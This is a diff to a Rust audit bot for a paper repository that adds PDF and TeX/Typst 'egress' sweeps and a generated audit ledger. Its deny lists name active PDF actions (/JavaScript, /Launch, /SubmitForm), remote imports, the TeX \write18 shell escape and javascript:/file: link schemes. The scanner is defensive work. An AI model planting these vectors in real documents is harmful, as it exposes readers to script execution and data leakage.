@@ -10,8 +10,9 @@
 //! layout hygiene, TikZ figure box-overflow & caption-width hygiene, Hexagon pdfLaTeX/MathJax
 //! abstract & no-Lean rules, TeX Live 2025 safe-PDF rules (`\pdfinfo`+`hyperref` dup-key ban &
 //! `microtype[expansion=false]`), APA/PRISMA 2020 & Palomar verification integration, companion
-//! `.typ` zero-license-bleed & `Ergentics, LLC` rights retention, scholarly lexical consistency,
-//! bibliography recency, and [OPEN] frontier citation coverage (31/31 traps I01-I31).
+//! `.typ` zero-license-bleed & `Ergentics, LLC` rights retention, fast ZFC finite-set font &
+//! egress sweeps (`I32`–`I33`), scholarly lexical consistency, bibliography recency, and [OPEN]
+//! frontier citation coverage (33/33 traps I01-I33).
 
 use std::collections::{BTreeMap, BTreeSet};
 use std::fs;
@@ -1719,10 +1720,668 @@ fn check_typ_companion_and_author_rights(
     errs
 }
 
+/// Fast ZFC (`ZFC - Inf` Ackermann HF bitset) Finite-Set Font & Egress Sweep (`I32`–`I33`).
+/// A document passes iff its Ackermann HF defect set equals `0u64` (empty set by Extensionality).
+const ZFC_E0_UNEMBEDDED_FONT: u64 = 1 << 0;
+const ZFC_E1_TYPE3_BITMAP_FONT: u64 = 1 << 1;
+const ZFC_E2_ACTIVE_PDF_EGRESS: u64 = 1 << 2;
+const ZFC_E3_UNALLOWLISTED_URI: u64 = 1 << 3;
+const ZFC_E4_HOST_OR_CDN_FONT: u64 = 1 << 4;
+const ZFC_E5_SOURCE_REMOTE_OR_SHELL: u64 = 1 << 5;
+
+const ZFC_PDF_ACTIVE_NAMES: &[&[u8]] = &[
+    b"/JavaScript",
+    b"/JS",
+    b"/OpenAction",
+    b"/AA",
+    b"/Launch",
+    b"/SubmitForm",
+    b"/ImportData",
+    b"/GoToR",
+    b"/GoToE",
+    b"/RichMedia",
+    b"/EmbeddedFile",
+    b"/Filespec",
+    b"/XFA",
+    b"/AcroForm",
+    b"/Sound",
+    b"/Movie",
+    b"/Rendition",
+];
+
+const ZFC_ALLOWED_URI_HOSTS: &[&str] = &[
+    "github.com",
+    "doi.org",
+    "dx.doi.org",
+    "www.doi.org",
+    "arxiv.org",
+    "www.arxiv.org",
+    "hexagonmath.org",
+    "palomar-registry.org",
+    "zenodo.org",
+    "www.zenodo.org",
+    "ntrs.nasa.gov",
+    "orcid.org",
+    "creativecommons.org",
+    "oeis.org",
+    "lmfdb.org",
+    "leanprover-community.github.io",
+];
+
+const ZFC_HOST_OR_CDN_FONT_TOKENS: &[&str] = &[
+    "/system/library/fonts",
+    "/library/fonts",
+    "/usr/share/fonts",
+    "c:\\windows\\fonts",
+    "fonts.googleapis.com",
+    "fonts.gstatic.com",
+    "use.typekit.net",
+    "cdn.jsdelivr.net",
+];
+
+const ZFC_SOURCE_REMOTE_OR_SHELL_TOKENS: &[&str] = &[
+    "#import \"http://",
+    "#import \"https://",
+    "#import 'http://",
+    "#import 'https://",
+    "@import \"http://",
+    "@import \"https://",
+    "@import 'http://",
+    "@import 'https://",
+    "@preview/",
+    "\\write18",
+    "\\href{javascript:",
+    "\\href{file://",
+    "\\href{data:",
+];
+
+#[inline]
+const fn is_pdf_delim(b: u8) -> bool {
+    matches!(
+        b,
+        b' ' | b'\t' | b'\r' | b'\n' | b'/' | b'<' | b'>' | b'(' | b')' | b'[' | b']' | b'{' | b'}' | b'%'
+    )
+}
+
+#[inline]
+const fn is_pdf_ws(b: u8) -> bool {
+    matches!(b, b' ' | b'\t' | b'\r' | b'\n')
+}
+
+fn find_bytes(hay: &[u8], needle: &[u8], start: usize) -> Option<usize> {
+    if needle.is_empty() || start + needle.len() > hay.len() {
+        return None;
+    }
+    let first = needle[0];
+    let mut i = start;
+    let limit = hay.len() - needle.len();
+    while i <= limit {
+        if hay[i] == first && &hay[i..i + needle.len()] == needle {
+            return Some(i);
+        }
+        i += 1;
+    }
+    None
+}
+
+/// Strip binary `stream ... endstream` payloads in a single linear pass so PDF dictionary checks
+/// never suffer false positives from FlateDecode compressed bytes.
+fn strip_pdf_streams(raw: &[u8]) -> Vec<u8> {
+    let mut out = Vec::with_capacity(raw.len() / 8 + 256);
+    let mut i = 0usize;
+    let n = raw.len();
+    while i < n {
+        let Some(pos) = find_bytes(raw, b"stream", i) else {
+            out.extend_from_slice(&raw[i..]);
+            break;
+        };
+        let prev_ok = pos == 0 || is_pdf_ws(raw[pos - 1]) || raw[pos - 1] == b'>';
+        let nl_len = if pos + 6 < n && raw[pos + 6] == b'\n' {
+            1
+        } else if pos + 7 < n && raw[pos + 6] == b'\r' && raw[pos + 7] == b'\n' {
+            2
+        } else {
+            0
+        };
+        if prev_ok && nl_len > 0 {
+            out.extend_from_slice(&raw[i..pos]);
+            out.extend_from_slice(b" stream endstream ");
+            let body_start = pos + 6 + nl_len;
+            if let Some(end_pos) = find_bytes(raw, b"endstream", body_start) {
+                i = end_pos + 9;
+                continue;
+            }
+            break;
+        }
+        out.extend_from_slice(&raw[i..pos + 6]);
+        i = pos + 6;
+    }
+    out
+}
+
+fn has_pdf_name_token(buf: &[u8], name: &[u8]) -> bool {
+    let mut pos = 0usize;
+    while let Some(found) = find_bytes(buf, name, pos) {
+        let end = found + name.len();
+        if end == buf.len() || is_pdf_delim(buf[end]) {
+            return true;
+        }
+        pos = found + 1;
+    }
+    false
+}
+
+fn has_pdf_type_value(body: &[u8], val: &[u8]) -> bool {
+    let mut pos = 0usize;
+    while let Some(found) = find_bytes(body, b"/Type", pos) {
+        let mut cur = found + 5;
+        if cur < body.len() && !is_pdf_delim(body[cur]) {
+            pos = found + 1;
+            continue;
+        }
+        while cur < body.len() && is_pdf_ws(body[cur]) {
+            cur += 1;
+        }
+        if cur + val.len() <= body.len() && &body[cur..cur + val.len()] == val {
+            let end = cur + val.len();
+            if end == body.len() || is_pdf_delim(body[end]) {
+                return true;
+            }
+        }
+        pos = found + 1;
+    }
+    false
+}
+
+fn has_pdf_subtype_value(body: &[u8], val: &[u8]) -> bool {
+    let mut pos = 0usize;
+    while let Some(found) = find_bytes(body, b"/Subtype", pos) {
+        let mut cur = found + 8;
+        if cur < body.len() && !is_pdf_delim(body[cur]) {
+            pos = found + 1;
+            continue;
+        }
+        while cur < body.len() && is_pdf_ws(body[cur]) {
+            cur += 1;
+        }
+        if cur + val.len() <= body.len() && &body[cur..cur + val.len()] == val {
+            let end = cur + val.len();
+            if end == body.len() || is_pdf_delim(body[end]) {
+                return true;
+            }
+        }
+        pos = found + 1;
+    }
+    false
+}
+
+fn parse_pdf_uint(buf: &[u8], start: usize) -> Option<(u32, usize)> {
+    let mut cur = start;
+    while cur < buf.len() && is_pdf_ws(buf[cur]) {
+        cur += 1;
+    }
+    let d0 = cur;
+    let mut val: u32 = 0;
+    while cur < buf.len() && buf[cur].is_ascii_digit() {
+        val = val.checked_mul(10)?.checked_add(u32::from(buf[cur] - b'0'))?;
+        cur += 1;
+    }
+    if cur == d0 {
+        None
+    } else {
+        Some((val, cur))
+    }
+}
+
+fn find_pdf_indirect_ref(body: &[u8], key: &[u8]) -> Option<u32> {
+    let mut pos = 0usize;
+    while let Some(found) = find_bytes(body, key, pos) {
+        let mut cur = found + key.len();
+        if cur < body.len() && !is_pdf_delim(body[cur]) {
+            pos = found + 1;
+            continue;
+        }
+        while cur < body.len() && (is_pdf_ws(body[cur]) || body[cur] == b'[') {
+            cur += 1;
+        }
+        if let Some((oid, after_oid)) = parse_pdf_uint(body, cur)
+            && let Some((_gen, after_gen)) = parse_pdf_uint(body, after_oid)
+        {
+            let mut rpos = after_gen;
+            while rpos < body.len() && is_pdf_ws(body[rpos]) {
+                rpos += 1;
+            }
+            if body.get(rpos) == Some(&b'R')
+                && (rpos + 1 == body.len() || is_pdf_delim(body[rpos + 1]))
+            {
+                return Some(oid);
+            }
+        }
+        pos = found + 1;
+    }
+    None
+}
+
+fn parse_pdf_objects(dict: &[u8]) -> Vec<(u32, &[u8])> {
+    let mut objs = Vec::new();
+    let mut i = 0usize;
+    let n = dict.len();
+    while i < n {
+        if dict[i].is_ascii_digit()
+            && (i == 0 || is_pdf_ws(dict[i - 1]))
+            && let Some((oid, a1)) = parse_pdf_uint(dict, i)
+            && a1 < n
+            && is_pdf_ws(dict[a1])
+            && let Some((_gen, a2)) = parse_pdf_uint(dict, a1)
+            && a2 < n
+            && is_pdf_ws(dict[a2])
+        {
+            let mut k = a2;
+            while k < n && is_pdf_ws(dict[k]) {
+                k += 1;
+            }
+            if k + 3 <= n
+                && &dict[k..k + 3] == b"obj"
+                && (k + 3 == n || is_pdf_delim(dict[k + 3]))
+                && let Some(end_pos) = find_bytes(dict, b"endobj", k + 3)
+            {
+                objs.push((oid, &dict[k + 3..end_pos]));
+                i = end_pos + 6;
+                continue;
+            }
+        }
+        i += 1;
+    }
+    objs
+}
+
+fn is_allowlisted_https_uri(uri: &str) -> bool {
+    let trimmed = uri.trim();
+    if trimmed.len() <= 8 || !trimmed[..8].eq_ignore_ascii_case("https://") {
+        return false;
+    }
+    let rest = &trimmed[8..];
+    let host_end = rest
+        .find(|c: char| matches!(c, '/' | '?' | '#' | ':'))
+        .unwrap_or(rest.len());
+    let host = rest[..host_end].to_ascii_lowercase();
+    if host.is_empty() || host.contains('@') {
+        return false;
+    }
+    ZFC_ALLOWED_URI_HOSTS.contains(&host.as_str())
+}
+
+#[derive(Clone, Default)]
+struct ZfcPdfStats {
+    hf_defects: u64,
+    fonts_total: usize,
+    fonts_embedded: usize,
+    fonts_type3: usize,
+    active_tokens: usize,
+    uris_total: usize,
+    uris_allowlisted: usize,
+    objstm_compressed: bool,
+}
+
+#[derive(Clone)]
+struct ZfcWorkspaceRow {
+    rel: String,
+    pdf_count: usize,
+    objstm_pdf_count: usize,
+    src_count: usize,
+    fonts_total: usize,
+    fonts_embedded: usize,
+    fonts_type3: usize,
+    active_tokens: usize,
+    uris_total: usize,
+    uris_allowlisted: usize,
+    hf_defects: u64,
+}
+
+fn zfc_sweep_pdf_with_stats(pdf_bytes: &[u8], label: &str) -> (ZfcPdfStats, Vec<String>) {
+    let mut st = ZfcPdfStats::default();
+    let mut errs = Vec::new();
+    let dict = strip_pdf_streams(pdf_bytes);
+
+    for &tok in ZFC_PDF_ACTIVE_NAMES {
+        if has_pdf_name_token(&dict, tok) {
+            st.hf_defects |= ZFC_E2_ACTIVE_PDF_EGRESS;
+            st.active_tokens += 1;
+            errs.push(format!(
+                "{label}: active PDF egress/script dictionary token `{}` rejected by ZFC sweep (I32).",
+                String::from_utf8_lossy(tok)
+            ));
+        }
+    }
+
+    if has_pdf_name_token(&dict, b"/ObjStm") {
+        st.objstm_compressed = true;
+    } else {
+        let objs = parse_pdf_objects(&dict);
+        let mut fd_embedded: BTreeMap<u32, bool> = BTreeMap::new();
+        let mut cid_to_fd: BTreeMap<u32, u32> = BTreeMap::new();
+        let mut fonts: Vec<(u32, bool, bool, Option<u32>, Option<u32>)> = Vec::new();
+
+        for &(oid, body) in &objs {
+            if has_pdf_type_value(body, b"/FontDescriptor") {
+                let emb = has_pdf_name_token(body, b"/FontFile")
+                    || has_pdf_name_token(body, b"/FontFile2")
+                    || has_pdf_name_token(body, b"/FontFile3");
+                fd_embedded.insert(oid, emb);
+            }
+            if has_pdf_subtype_value(body, b"/CIDFontType0")
+                || has_pdf_subtype_value(body, b"/CIDFontType2")
+            {
+                if let Some(fd) = find_pdf_indirect_ref(body, b"/FontDescriptor") {
+                    cid_to_fd.insert(oid, fd);
+                }
+            }
+            if has_pdf_type_value(body, b"/Font")
+                && !has_pdf_subtype_value(body, b"/CIDFontType0")
+                && !has_pdf_subtype_value(body, b"/CIDFontType2")
+            {
+                let is_type3 = has_pdf_subtype_value(body, b"/Type3");
+                let is_type0 = has_pdf_subtype_value(body, b"/Type0");
+                let fd = find_pdf_indirect_ref(body, b"/FontDescriptor");
+                let desc = find_pdf_indirect_ref(body, b"/DescendantFonts");
+                fonts.push((oid, is_type3, is_type0, fd, desc));
+            }
+        }
+
+        for (oid, is_type3, is_type0, fd, desc) in fonts {
+            st.fonts_total += 1;
+            if is_type3 {
+                st.fonts_type3 += 1;
+                st.hf_defects |= ZFC_E1_TYPE3_BITMAP_FONT;
+                errs.push(format!(
+                    "{label}: PDF obj {oid} uses unportable `/Subtype /Type3` bitmap font (I32)."
+                ));
+            } else if is_type0 {
+                let emb = desc
+                    .and_then(|cid| cid_to_fd.get(&cid).copied())
+                    .and_then(|dfd| fd_embedded.get(&dfd).copied())
+                    .unwrap_or(false);
+                if emb {
+                    st.fonts_embedded += 1;
+                } else {
+                    st.hf_defects |= ZFC_E0_UNEMBEDDED_FONT;
+                    errs.push(format!(
+                        "{label}: PDF Type0 font obj {oid} missing embedded `/FontFile*` stream (font-egress substitution risk, I32)."
+                    ));
+                }
+            } else {
+                let emb = fd
+                    .and_then(|fid| fd_embedded.get(&fid).copied())
+                    .unwrap_or(false);
+                if emb {
+                    st.fonts_embedded += 1;
+                } else {
+                    st.hf_defects |= ZFC_E0_UNEMBEDDED_FONT;
+                    errs.push(format!(
+                        "{label}: PDF font obj {oid} missing embedded `/FontFile*` stream (Standard-14 / host font egress risk, I32)."
+                    ));
+                }
+            }
+        }
+    }
+
+    let mut pos = 0usize;
+    while let Some(found) = find_bytes(&dict, b"/URI", pos) {
+        let mut cur = found + 4;
+        if cur < dict.len() && !is_pdf_delim(dict[cur]) {
+            pos = found + 1;
+            continue;
+        }
+        while cur < dict.len() && is_pdf_ws(dict[cur]) {
+            cur += 1;
+        }
+        if dict.get(cur) == Some(&b'(') {
+            cur += 1;
+            let mut uri_bytes = Vec::new();
+            let mut depth = 1usize;
+            while cur < dict.len() && depth > 0 {
+                let b = dict[cur];
+                if b == b'\\' && cur + 1 < dict.len() {
+                    uri_bytes.push(dict[cur + 1]);
+                    cur += 2;
+                    continue;
+                }
+                if b == b'(' {
+                    depth += 1;
+                    uri_bytes.push(b);
+                } else if b == b')' {
+                    depth -= 1;
+                    if depth > 0 {
+                        uri_bytes.push(b);
+                    }
+                } else {
+                    uri_bytes.push(b);
+                }
+                cur += 1;
+            }
+            let uri_s = String::from_utf8_lossy(&uri_bytes);
+            st.uris_total += 1;
+            if is_allowlisted_https_uri(&uri_s) {
+                st.uris_allowlisted += 1;
+            } else {
+                st.hf_defects |= ZFC_E3_UNALLOWLISTED_URI;
+                errs.push(format!(
+                    "{label}: non-HTTPS or unallowlisted external PDF `/URI` `{uri_s}` rejected by ZFC egress allowlist (I32)."
+                ));
+            }
+        } else if dict.get(cur) == Some(&b'<') {
+            st.uris_total += 1;
+            st.hf_defects |= ZFC_E3_UNALLOWLISTED_URI;
+            errs.push(format!(
+                "{label}: hex-obfuscated PDF `/URI <...>` rejected by ZFC egress sweep (I32)."
+            ));
+        }
+        pos = found + 1;
+    }
+
+    let dict_lower = String::from_utf8_lossy(&dict).to_ascii_lowercase();
+    for &tok in ZFC_HOST_OR_CDN_FONT_TOKENS {
+        if dict_lower.contains(tok) {
+            st.hf_defects |= ZFC_E4_HOST_OR_CDN_FONT;
+            errs.push(format!(
+                "{label}: host OS font path or remote font CDN `{tok}` detected in PDF dictionaries (I32)."
+            ));
+        }
+    }
+
+    (st, errs)
+}
+
+fn zfc_sweep_pdf_font_and_egress(pdf_bytes: &[u8], label: &str) -> (u64, Vec<String>) {
+    let (st, errs) = zfc_sweep_pdf_with_stats(pdf_bytes, label);
+    (st.hf_defects, errs)
+}
+
+fn zfc_sweep_source_font_egress(src: &str, label: &str) -> (u64, Vec<String>) {
+    let mut hf_defects: u64 = 0;
+    let mut errs = Vec::new();
+    let lower = src.to_ascii_lowercase();
+    for &tok in ZFC_HOST_OR_CDN_FONT_TOKENS {
+        if lower.contains(tok) {
+            hf_defects |= ZFC_E4_HOST_OR_CDN_FONT;
+            errs.push(format!(
+                "{label}: host OS font path or remote font CDN `{tok}` forbidden in TeX/Typst source (I33)."
+            ));
+        }
+    }
+    for &tok in ZFC_SOURCE_REMOTE_OR_SHELL_TOKENS {
+        if lower.contains(tok) {
+            hf_defects |= ZFC_E5_SOURCE_REMOTE_OR_SHELL;
+            errs.push(format!(
+                "{label}: remote package/font import or shell/URI egress directive `{tok}` forbidden in TeX/Typst source (I33)."
+            ));
+        }
+    }
+    (hf_defects, errs)
+}
+
+fn render_zfc_egress_ledger(rows: &[ZfcWorkspaceRow]) -> (String, u64, u64) {
+    let mut sorted = rows.to_vec();
+    sorted.sort_by(|a, b| a.rel.cmp(&b.rel));
+
+    let mut state: u64 = 0x5A46_4345_4752_4531;
+    let mut xor_seal: u64 = 0;
+    let mut canon = String::new();
+
+    let mut tot_pdfs = 0usize;
+    let mut tot_objstm = 0usize;
+    let mut tot_srcs = 0usize;
+    let mut tot_fonts = 0usize;
+    let mut tot_emb = 0usize;
+    let mut tot_type3 = 0usize;
+    let mut tot_active = 0usize;
+    let mut tot_uris = 0usize;
+    let mut tot_uris_ok = 0usize;
+    let mut tot_defects: u64 = 0;
+
+    for r in &sorted {
+        tot_pdfs += r.pdf_count;
+        tot_objstm += r.objstm_pdf_count;
+        tot_srcs += r.src_count;
+        tot_fonts += r.fonts_total;
+        tot_emb += r.fonts_embedded;
+        tot_type3 += r.fonts_type3;
+        tot_active += r.active_tokens;
+        tot_uris += r.uris_total;
+        tot_uris_ok += r.uris_allowlisted;
+        tot_defects |= r.hf_defects;
+        let rec = format!(
+            "{}|{}|{}|{}|{}|{}|{}|{}|{}|{}|{}\n",
+            r.rel,
+            r.pdf_count,
+            r.objstm_pdf_count,
+            r.src_count,
+            r.fonts_total,
+            r.fonts_embedded,
+            r.fonts_type3,
+            r.active_tokens,
+            r.uris_total,
+            r.uris_allowlisted,
+            r.hf_defects
+        );
+        state = splitmix64(state ^ fnv1a_64(rec.as_bytes()));
+        xor_seal ^= state;
+        canon.push_str(&rec);
+    }
+    let fnv_seal = fnv1a_64(canon.as_bytes());
+    let uncomp_pdfs = tot_pdfs.saturating_sub(tot_objstm);
+    let clean_ws = sorted.iter().filter(|r| r.hf_defects == 0).count();
+
+    let mut md = String::with_capacity(6144);
+    md.push_str("# Morpheus ZFC Finite-Set Font & Document Egress Audit Ledger\n\n");
+    md.push_str(
+        "> **Auto-generated from live zero-crate Rust Ed. 2024 sweeps** by [`tests/intake_bot_rust/src/main.rs`](tests/intake_bot_rust/src/main.rs) (`I32`–`I33`) and cross-locked diff-scoped on every PR by [`tests/pr_bot_rust/src/main.rs`](tests/pr_bot_rust/src/main.rs) (`B19`–`B20`). Do not hand-edit — regenerate via `morpheus-intake-bot --write-egress-ledger` and verify byte-exact parity in `--audit-all` / CI.\n\n",
+    );
+    md.push_str("- **Formal Model:** `ZFC - Inf` Ackermann Hereditarily-Finite (`u64`) defect bitset `D <= 2^6 - 1`; a document or workspace is clean iff `D = 0` (empty set by Extensionality).\n");
+    md.push_str("- **Keyed SplitMix64 Ledger Seed:** `0x5a46434547524531`\n");
+    md.push_str(&format!(
+        "- **Deterministic Ledger Seal:** `xor=0x{xor_seal:016x}`, `fnv=0x{fnv_seal:016x}`\n"
+    ));
+    md.push_str(&format!(
+        "- **Portfolio Sweep Totals:** `{clean_ws}/{}` paper workspaces clean · `{tot_pdfs}` PDFs (`{uncomp_pdfs}` uncompressed `%PDF-1.4` full font-object audit + `{tot_objstm}` frozen `/ObjStm` baseline dictionary-egress audit) · `{tot_srcs}` TeX/Typst sources · `{tot_emb}/{tot_fonts}` inspected PDF font objects embedded (`{}` unembedded, `{tot_type3}` `/Type3`) · `{tot_active}` active PDF egress tokens · `{tot_uris_ok}/{tot_uris}` external `/URI` links on scholarly HTTPS allowlist (`{}` unallowlisted) · aggregate HF defect set `0x{tot_defects:02x}`.\n\n",
+        sorted.len(),
+        tot_fonts.saturating_sub(tot_emb),
+        tot_uris.saturating_sub(tot_uris_ok),
+    ));
+
+    md.push_str("## 1. ZFC (`ZFC - Inf`) Finite-Set Defect Atoms (`E0`–`E5`)\n\n");
+    md.push_str("| Bit | Atom | Formal Membership Criterion (Evaluated Outside `stream...endstream`) | Enforcement |\n");
+    md.push_str("| :---: | :--- | :--- | :--- |\n");
+    md.push_str("| `1 << 0` | `ZFC_E0_UNEMBEDDED_FONT` | Any `/Type /Font` object in an uncompressed (`0 /ObjStm`) PDF lacking an embedded `/FontFile`, `/FontFile2`, or `/FontFile3` stream (direct or via `/DescendantFonts` -> `CIDFont` -> `/FontDescriptor`), blocking Standard-14 / host font-substitution egress. | `I32`, `B19` |\n");
+    md.push_str("| `1 << 1` | `ZFC_E1_TYPE3_BITMAP_FONT` | Any `/Subtype /Type3` bitmap font dictionary in maintained paper or vector-figure PDFs. | `I32`, `B19` |\n");
+    md.push_str("| `1 << 2` | `ZFC_E2_ACTIVE_PDF_EGRESS` | Any exact PDF-delimiter-bounded active dictionary Name token (`/JavaScript`, `/JS`, `/OpenAction`, `/AA`, `/Launch`, `/SubmitForm`, `/ImportData`, `/GoToR`, `/GoToE`, `/RichMedia`, `/EmbeddedFile`, `/Filespec`, `/XFA`, `/AcroForm`, `/Sound`, `/Movie`, `/Rendition`). Delimiter parsing prevents false positives on subset font prefixes such as `/BaseFont/JSBZKE+...`. | `I32`, `B19` |\n");
+    md.push_str("| `1 << 3` | `ZFC_E3_UNALLOWLISTED_URI` | Any PDF `/URI (...)` link whose scheme is not `https://` or whose host is outside the `16`-host scholarly allowlist (`doi.org`, `arxiv.org`, `hexagonmath.org`, `palomar-registry.org`, `zenodo.org`, `github.com`, `orcid.org`, `ntrs.nasa.gov`, `oeis.org`, `lmfdb.org`, etc.), or any hex-obfuscated `/URI <...>`. | `I32`, `B19` |\n");
+    md.push_str("| `1 << 4` | `ZFC_E4_HOST_OR_CDN_FONT` | Any absolute OS font-directory path or remote web-font CDN host inside PDF dictionaries or TeX/Typst sources. | `I32`, `I33`, `B19`, `B20` |\n");
+    md.push_str("| `1 << 5` | `ZFC_E5_SOURCE_REMOTE_OR_SHELL` | Any remote Typst `#import` / CSS `@import` URL, Typst `@preview/` network package import, TeX `\\write18` shell escape, or active `javascript:` / `file://` / `data:` `\\href` scheme in TeX/Typst sources. | `I33`, `B20` |\n\n");
+
+    md.push_str("## 2. Per-Workspace Font & Egress Audit Matrix\n\n");
+    md.push_str("| Workspace | PDFs (`Uncomp / ObjStm`) | Fonts Embedded | `/Type3` | Active Egress | `/URI` Allowed | TeX/Typst Sources | HF Set `D` | Status |\n");
+    md.push_str("| :--- | :---: | :---: | :---: | :---: | :---: | :---: | :---: | :---: |\n");
+    for r in &sorted {
+        let u_pdfs = r.pdf_count.saturating_sub(r.objstm_pdf_count);
+        let fonts_cell = if r.fonts_total == 0 && r.objstm_pdf_count > 0 {
+            "*(ObjStm)*".to_string()
+        } else {
+            format!("`{}/{}`", r.fonts_embedded, r.fonts_total)
+        };
+        let status = if r.hf_defects == 0 { "**PASS**" } else { "**FAIL**" };
+        md.push_str(&format!(
+            "| `{}` | `{}` (`{u_pdfs} / {}`) | {} | `{}` | `{}` | `{}/{}` | `{}` | `0x{:02x}` | {} |\n",
+            r.rel,
+            r.pdf_count,
+            r.objstm_pdf_count,
+            fonts_cell,
+            r.fonts_type3,
+            r.active_tokens,
+            r.uris_allowlisted,
+            r.uris_total,
+            r.src_count,
+            r.hf_defects,
+            status,
+        ));
+    }
+    md.push('\n');
+
+    md.push_str("## 3. Frozen-Baseline Scope & Epistemic Boundaries (`Rule 5` & `NEG-E36`)\n\n");
+    md.push_str(&format!("1. **Uncompressed `%PDF-1.4` (`0 /ObjStm`) vs. Legacy `/ObjStm` Baselines:** All `{uncomp_pdfs}` zero-`ObjStm` PDFs across graduated `%PDF-1.4` manuscripts and vector TikZ figures undergo complete indirect-object `/Font` -> `/FontDescriptor` -> `/FontFile*` inspection (`E0`–`E4`). Earlier frozen `%PDF-1.5` baselines (`{tot_objstm}` PDFs across `PC-II`..`PC-VIII` & Paper `#14`) store indirect font dictionaries inside FlateDecode `/ObjStm` streams; per `AGENTS.md` Rule 5 & Rule 6, they are preserved untouched and audited honestly on uncompressed top-level dictionaries (`E2`–`E4`) plus their `.tex`/`.typ` sources (`E4`–`E5`).\n"));
+    md.push_str("2. **Root Frozen Paper `#01` Figures & Verbatim `cleanroom/` Intakes:** Root `paper/figures/*.pdf` (`8` legacy `/Type3` matplotlib figures from frozen Paper `#01`) and `papers/*/cleanroom/` verbatim intakes are strictly exempted from diff-scoped PR mutation gates (`B19`–`B20`) per `AGENTS.md` Rule 5.\n");
+    md.push_str("3. **Exact PDF Name Delimiter Boundary (`NEG-E36`):** PDF Name tokens are checked strictly on ISO 32000-1 delimiter boundaries outside `stream...endstream`, eliminating `/JS` false positives on real embedded subset font names (e.g. `/BaseFont/JSBZKE+DejaVuSansMono-Bold` in `wp031_3d_j2_hil`) while deterministically trapping every genuine `/JS` or `/JavaScript` dictionary key.\n\n");
+
+    md.push_str("## 4. Adversarial Traps & Regeneration\n\n");
+    md.push_str("- **Intake Bot (`tests/intake_bot_rust`):** `I32_ZFC_PDF_FONT_AND_EGRESS_SWEEP` (8 sub-controls incl. `/JSBZKE+` negative control, Standard-14, Type0->CIDFont, `/Type3`, `/JS`, unallowlisted `/URI`, hex `/URI <...>`, font CDN) and `I33_ZFC_SOURCE_FONT_AND_REMOTE_EGRESS_SWEEP` (8 sub-controls incl. clean LaTeX/Typst, OS font paths, font CDNs, `@preview/`, remote `#import`, `\\write18`, `javascript:` `\\href`).\n");
+    md.push_str("- **PR Gatekeeper (`tests/pr_bot_rust`):** `B19_ZFC_DIFF_PDF_FONT_AND_EGRESS_SWEEP` and `B20_ZFC_DIFF_SOURCE_FONT_EGRESS_SWEEP` (diff-scoped on new/edited PDFs & TeX/Typst files, enforcing frozen-baseline exemptions).\n");
+    md.push_str("- **Regenerate & Verify:**\n  ```bash\n  ./tests/intake_bot_rust/target/release/morpheus-intake-bot --write-egress-ledger\n  ./tests/intake_bot_rust/target/release/morpheus-intake-bot --self-test --audit-all\n  ```\n");
+
+    (md, xor_seal, fnv_seal)
+}
+
+impl ZfcWorkspaceRow {
+    fn new(rel: String) -> Self {
+        Self {
+            rel,
+            pdf_count: 0,
+            objstm_pdf_count: 0,
+            src_count: 0,
+            fonts_total: 0,
+            fonts_embedded: 0,
+            fonts_type3: 0,
+            active_tokens: 0,
+            uris_total: 0,
+            uris_allowlisted: 0,
+            hf_defects: 0,
+        }
+    }
+
+    fn record_pdf(&mut self, st: &ZfcPdfStats) {
+        self.pdf_count += 1;
+        if st.objstm_compressed {
+            self.objstm_pdf_count += 1;
+        }
+        self.fonts_total += st.fonts_total;
+        self.fonts_embedded += st.fonts_embedded;
+        self.fonts_type3 += st.fonts_type3;
+        self.active_tokens += st.active_tokens;
+        self.uris_total += st.uris_total;
+        self.uris_allowlisted += st.uris_allowlisted;
+        self.hf_defects |= st.hf_defects;
+    }
+
+    fn record_src(&mut self, defects: u64) {
+        self.src_count += 1;
+        self.hf_defects |= defects;
+    }
+}
+
 struct WorkspaceInfo {
     rel: String,
     has_cleanroom: bool,
     planes: Vec<&'static str>,
+    zfc: ZfcWorkspaceRow,
 }
 
 fn has_ext_file(dir: &Path, ext: &str) -> bool {
@@ -1757,6 +2416,7 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
         .unwrap_or(paper_dir)
         .to_string_lossy()
         .replace('\\', "/");
+    let mut zfc_row = ZfcWorkspaceRow::new(rel.clone());
 
     let cr_dir = paper_dir.join("cleanroom");
     let mut cr_files = Vec::new();
@@ -1828,9 +2488,19 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
         if !paper_dir.join("README.md").is_file() {
             errs.push(format!("{rel}: missing README.md intake card."));
         }
+        for tf in &typ_files {
+            if let Ok(typ_s) = fs::read_to_string(tf) {
+                let (d, z_errs) = zfc_sweep_source_font_egress(&typ_s, &rel);
+                zfc_row.record_src(d);
+                errs.extend(z_errs);
+            }
+        }
         for pf in &pdf_files {
             if let Ok(pdf_bytes) = fs::read(pf) {
                 errs.extend(check_pdf_page_density(&pdf_bytes, false, &rel));
+                let (st, z_errs) = zfc_sweep_pdf_with_stats(&pdf_bytes, &rel);
+                zfc_row.record_pdf(&st);
+                errs.extend(z_errs);
             }
         }
         return (
@@ -1839,6 +2509,7 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
                 rel,
                 has_cleanroom,
                 planes,
+                zfc: zfc_row,
             },
         );
     }
@@ -1847,6 +2518,30 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
     let typ_text = typ_files
         .first()
         .and_then(|p| fs::read_to_string(p).ok());
+    for tf in &tex_files {
+        if let Ok(ts) = fs::read_to_string(tf) {
+            let tlabel = tf
+                .strip_prefix(root)
+                .unwrap_or(tf)
+                .to_string_lossy()
+                .replace('\\', "/");
+            let (d, z_errs) = zfc_sweep_source_font_egress(&ts, &tlabel);
+            zfc_row.record_src(d);
+            errs.extend(z_errs);
+        }
+    }
+    for tf in &typ_files {
+        if let Ok(ts) = fs::read_to_string(tf) {
+            let tlabel = tf
+                .strip_prefix(root)
+                .unwrap_or(tf)
+                .to_string_lossy()
+                .replace('\\', "/");
+            let (d, z_errs) = zfc_sweep_source_font_egress(&ts, &tlabel);
+            zfc_row.record_src(d);
+            errs.extend(z_errs);
+        }
+    }
     let is_zero_objstm_edition = tex_text.contains("\\pdfobjcompresslevel=0");
 
     let mut ran_cleanroom_tex_traps = false;
@@ -1912,20 +2607,34 @@ fn audit_paper_dir(root: &Path, paper_dir: &Path) -> (Vec<String>, WorkspaceInfo
     for pf in &pdf_files {
         if let Ok(pdf_bytes) = fs::read(pf) {
